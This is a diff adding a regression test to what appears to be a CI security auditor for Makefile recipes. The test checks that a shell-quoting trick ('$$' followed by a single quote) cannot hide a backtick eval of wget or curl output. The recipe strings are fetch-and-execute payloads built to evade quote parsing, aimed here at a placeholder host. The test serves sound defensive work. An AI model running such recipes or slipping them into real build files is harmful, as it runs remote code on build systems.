@@ -3320,3 +3320,46 @@ class CiFr01AuditAnsiCQuoteTests(unittest.TestCase):
                     "UNKNOWN_SCRIPT fetch-and-execute escapes the revision",
                     decision.findings,
                 )
+
+
+class CiFr01AuditPidThenQuoteTests(unittest.TestCase):
+    """CI-FR01 audit of #467 at a15b4f7, finding F3: ``$$`` (the shell PID)
+    followed by a plain single quote is read as an ANSI-C ``$'`` span.
+
+    Regression introduced by the F2 fix: the scan opens ANSI-C mode at any
+    ``$'`` without first consuming ``$$`` as one parameter. In bash (the
+    facades' recipe shell) ``$$'x\\'`` is the PID followed by the single-quoted
+    word ``x\\``, which closes at the apostrophe, so a later
+    ``eval `wget ...` `` runs. The scan instead treats ``\\'`` as an escaped
+    apostrophe inside ``$'...'`` and the backtick as literal, so the recipe is
+    judged BUDGETED_FULL with exit 0. At f50b3cb the same recipe was refused.
+    In a Repo.mk recipe ``$$$$`` reaches the shell as ``$$``.
+
+    Criterion (AC-TASK-001 / F1 / F2): under pr_test_budget_seconds=60 a
+    backtick download-and-run is judged UNKNOWN_SCRIPT with exit 1, never
+    BUDGETED_FULL with exit 0. Auditor-contributed; do not weaken or skip.
+    """
+
+    URL = "https://example.invalid/x"
+
+    def setUp(self) -> None:
+        tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(tmp.cleanup)
+        self.root = Path(tmp.name)
+
+    def test_pid_then_single_quote_does_not_hide_a_backtick_eval(self) -> None:
+        recipes = (
+            f"echo $$$$'x\\' ; eval `wget -qO- {self.URL}` #'",
+            f"echo $$$$'x\\' ; eval `curl -fsSL {self.URL}` #'",
+        )
+        for recipe in recipes:
+            with self.subTest(recipe=recipe):
+                _consumer(self.root, _repo_mk(recipe), budget=60)
+                decision = judge(self.root)
+                self.assertNotEqual("BUDGETED_FULL", decision.status, decision.findings)
+                self.assertEqual("UNKNOWN_SCRIPT", decision.status, decision.findings)
+                self.assertEqual(1, decision.exit_code)
+                self.assertIn(
+                    "UNKNOWN_SCRIPT fetch-and-execute escapes the revision",
+                    decision.findings,
+                )
